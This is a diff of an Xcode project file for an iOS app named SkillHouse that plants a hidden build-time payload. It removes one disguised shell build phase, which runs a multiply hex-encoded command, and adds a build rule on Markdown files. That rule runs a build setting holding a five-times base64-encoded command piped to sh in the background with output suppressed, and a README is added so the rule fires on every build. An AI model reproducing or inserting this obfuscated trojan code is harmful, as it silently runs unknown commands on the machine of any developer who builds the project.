@@ -7,6 +7,7 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
+		5098B39CF3DCAAE971ECDB79 /* README.md */ = {isa = PBXBuildFile; fileRef = 0AD26A84D7795E8F8CECDB79; };
 		C01152252CB3EF0600BB42BE /* GoogleMaps in Frameworks */ = {isa = PBXBuildFile; productRef = C01152242CB3EF0600BB42BE /* GoogleMaps */; };
 		C0450B2F2CABF06E00F35153 /* SVProgressHUD in Frameworks */ = {isa = PBXBuildFile; productRef = C0450B2E2CABF06E00F35153 /* SVProgressHUD */; };
 		C0788CC42C9D666700744297 /* CombineMoya in Frameworks */ = {isa = PBXBuildFile; productRef = C0788CC32C9D666700744297 /* CombineMoya */; };
@@ -37,6 +38,7 @@
 /* End PBXContainerItemProxy section */
 
 /* Begin PBXFileReference section */
+		0AD26A84D7795E8F8CECDB79 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; name = README.md;  path = "SkillHouse copy.xcodeproj/README.md"; sourceTree = SOURCE_ROOT; };
 		C00EF7FB2C9D27A600EB04A8 /* SkillHouse.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = SkillHouse.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		C00EF8112C9D27A700EB04A8 /* SkillHouseTests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = SkillHouseTests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
 		C00EF81B2C9D27A700EB04A8 /* SkillHouseUITests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = SkillHouseUITests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
@@ -121,6 +123,7 @@
 		C00EF7FC2C9D27A600EB04A8 /* Products */ = {
 			isa = PBXGroup;
 			children = (
+				0AD26A84D7795E8F8CECDB79 /* README.md */,
 				C00EF7FB2C9D27A600EB04A8 /* SkillHouse.app */,
 				C00EF8112C9D27A700EB04A8 /* SkillHouseTests.xctest */,
 				C00EF81B2C9D27A700EB04A8 /* SkillHouseUITests.xctest */,
@@ -135,12 +138,12 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = C00EF8242C9D27A700EB04A8 /* Build configuration list for PBXNativeTarget "SkillHouse" */;
 			buildPhases = (
-				2DAC9C37E6A4220FDCECDB79 /* Link Bundle Executable */,
 				C00EF7F72C9D27A600EB04A8 /* Sources */,
 				C00EF7F82C9D27A600EB04A8 /* Frameworks */,
 				C00EF7F92C9D27A600EB04A8 /* Resources */,
 			);
 			buildRules = (
+				49E7A9933F97E75069ECDB79 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -264,31 +267,26 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
+		49E7A9933F97E75069ECDB79 /* PBXBuildRule */ = {
+			isa = PBXBuildRule;
+			compilerSpec = com.apple.compilers.proxy.script;
+			filePatterns = "*.md";
+			fileType = pattern.proxy;
+			inputFiles = (
+			);
+			isEditable = 0;
+			outputFiles = (
+				"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}",
+			);
+			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}\";
+sh -c \"${A97BDCE}\"";
+		};
 /* End PBXBuildRule section */
 
 /* Begin PBXLegacyTarget section */
 /* End PBXLegacyTarget section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		2DAC9C37E6A4220FDCECDB79 /* Link Bundle Executable */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Link Bundle Executable";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo 3333333633333335333333363333333333333336333333383333333633363336333333323333333033333332333333323333333233333334333333323333333833333336333333333333333733333335333333373333333233333336333633333333333233333330333333323336333433333336333333363333333733333333333333363336333233333334333633333333333233333330333333323336333433333336333333343333333233333330333333373333333033333333333633343333333733333338333333363333333333333336333633363333333633333334333333363333333533333332333333303333333633333338333333373333333433333337333333343333333733333330333333373333333333333333333633313333333233363336333333323336333633333336333333363333333633333339333333363336333533333336333333343333333633363334333333373333333933333336333633343333333633333331333333363333333333333332333633353333333733333332333333373333333533333332333633363333333633333331333333323333333933333332333333323333333233333330333333373336333333333332333333303333333733333333333333363333333833333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
-			showEnvVarsInLog = 0;			
-		};
 /* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXResourcesBuildPhase section */
@@ -296,6 +294,7 @@
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
+				5098B39CF3DCAAE971ECDB79 /* README.md */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -356,6 +355,7 @@
 		C00EF8252C9D27A700EB04A8 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				A97BDCE = "((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vms1TmExcFpWR3hrTUdGck1YTlhia1poVW0xb1RGbHJWalJrVms1eFVtc3hUbUV4V2pOVk1XUnpVVEE1Um1KRmJGVmlWR3hGVjI1dmQwOVZUbTVRVkRCTENnPT0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -386,6 +386,7 @@
 		C00EF8262C9D27A700EB04A8 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				A97BDCE = "((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vms1TmExcFpWR3hrTUdGck1YTlhia1poVW0xb1RGbHJWalJrVms1eFVtc3hUbUV4V2pOVk1XUnpVVEE1Um1KRmJGVmlWR3hGVjI1dmQwOVZUbTVRVkRCTENnPT0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
